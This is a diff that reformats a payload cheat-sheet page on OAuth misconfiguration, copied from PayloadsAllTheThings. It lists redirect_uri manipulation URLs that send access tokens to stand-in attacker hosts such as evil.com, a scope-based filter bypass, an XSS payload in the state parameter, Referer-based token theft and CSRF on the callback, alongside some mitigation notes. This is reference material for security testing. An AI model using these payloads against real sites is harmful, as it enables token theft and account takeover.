@@ -1,43 +1,42 @@
 # OAuth Misconfiguration
 
-Source page: https://hexbrainai.com/payloads/OAuth%20Misconfiguration
+---
 
-## Overview
+> Kategori: **Auth & Access Logic** · Total Bab: **7** · Sumber: https://hexbrainai.com/payloads/OAuth%20Misconfiguration
+
+---
+
+## 1. Overview
 
 > OAuth is a widely-used authorization framework that allows third-party applications to access user data without exposing user credentials. However, improper configuration and implementation of OAuth can lead to severe security vulnerabilities. This document explores common OAuth misconfigurations, potential attack vectors, and best practices for mitigating these risks.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/OAuth%20Misconfiguration/README.md#oauth-misconfiguration
 
-## Stealing OAuth Token via referer
+---
 
-> Do you have HTML injection but can't get XSS? Are there any OAuth implementations on the site? If so, setup an img tag to your server and see if there's a way to get the victim there (redirect, etc.) after login to steal OAuth tokens via referer -
-> @abugzlife1
+## 2. Stealing OAuth Token via referer
 
-Sources:
+> Do you have HTML injection but can't get XSS? Are there any OAuth implementations on the site? If so, setup an img tag to your server and see if there's a way to get the victim there (redirect, etc.) after login to steal OAuth tokens via referer - [@abugzlife1](https://twitter.com/abugzlife1/status/1125663944272748544)
+
+**Referensi:**
 - https://twitter.com/abugzlife1/status/1125663944272748544
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/OAuth%20Misconfiguration/README.md#stealing-oauth-token-via-referer
 
-## Grabbing OAuth Token via redirect_uri
+---
+
+## 3. Grabbing OAuth Token via redirect_uri
 
 Redirect to a controlled domain to get the access token
 
-powershell
-2 lines
-Copy
-
-```
+```powershell
 https://www.example.com/signin/authorize?[...]&redirect_uri=https://demo.example.com/loginsuccessful
 https://www.example.com/signin/authorize?[...]&redirect_uri=https://localhost.evil.com
 ```
 
 Redirect to an accepted Open URL in to get the access token
 
-powershell
-2 lines
-Copy
-
-```
+```powershell
 https://www.example.com/oauth20_authorize.srf?[...]&redirect_uri=https://accounts.google.com/BackToAuthSubTarget?next=https://evil.com
 https://www.example.com/oauth2/authorize?[...]&redirect_uri=https%3A%2F%2Fapps.facebook.com%2Fattacker%2F
 ```
@@ -46,52 +45,51 @@ OAuth implementations should never whitelist entire domains, only a few URLs so 
 
 Sometimes you need to change the scope to an invalid one to bypass a filter on redirect_uri:
 
-powershell
-Copy
-
-```
+```powershell
 https://www.example.com/admin/oauth/authorize?[...]&scope=a&redirect_uri=https://evil.com
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/OAuth%20Misconfiguration/README.md#grabbing-oauth-token-via-redirect_uri
 
-## Executing XSS via redirect_uri
+---
 
-powershell
-Copy
+## 4. Executing XSS via redirect_uri
 
-```
+```powershell
 https://example.com/oauth/v1/authorize?[...]&redirect_uri=data%3Atext%2Fhtml%2Ca&state=<script>alert('XSS')</script>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/OAuth%20Misconfiguration/README.md#executing-xss-via-redirect_uri
 
-## OAuth Private Key Disclosure
+---
+
+## 5. OAuth Private Key Disclosure
 
 Some Android/iOS app can be decompiled and the OAuth Private key can be accessed.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/OAuth%20Misconfiguration/README.md#oauth-private-key-disclosure
 
-## Authorization Code Rule Violation
+---
 
-> The client MUST NOT use the authorization code  more than once.
+## 6. Authorization Code Rule Violation
 
-If an authorization code is used more than once, the authorization server MUST deny the request
-and SHOULD revoke (when possible) all tokens previously issued based on that authorization code.
+> The client MUST NOT use the authorization code more than once.
 
-Sources:
+If an authorization code is used more than once, the authorization server MUST deny the request and SHOULD revoke (when possible) all tokens previously issued based on that authorization code.
+
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/OAuth%20Misconfiguration/README.md#authorization-code-rule-violation
 
-## Cross-Site Request Forgery
+---
 
-Applications that do not check for a valid CSRF token in the OAuth callback are vulnerable. This can be exploited by initializing the OAuth flow and intercepting the callback (
-https://example.com/callback?code=AUTHORIZATION_CODE
-). This URL can be used in CSRF attacks.
+## 7. Cross-Site Request Forgery
+
+Applications that do not check for a valid CSRF token in the OAuth callback are vulnerable. This can be exploited by initializing the OAuth flow and intercepting the callback (`https://example.com/callback?code=AUTHORIZATION_CODE`). This URL can be used in CSRF attacks.
 
 > The client MUST implement CSRF protection for its redirection URI. This is typically accomplished by requiring any request sent to the redirection URI endpoint to include a value that binds the request to the user-agent's authenticated state. The client SHOULD utilize the "state" request parameter to deliver this value to the authorization server when making an authorization request.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/OAuth%20Misconfiguration/README.md#cross-site-request-forgery
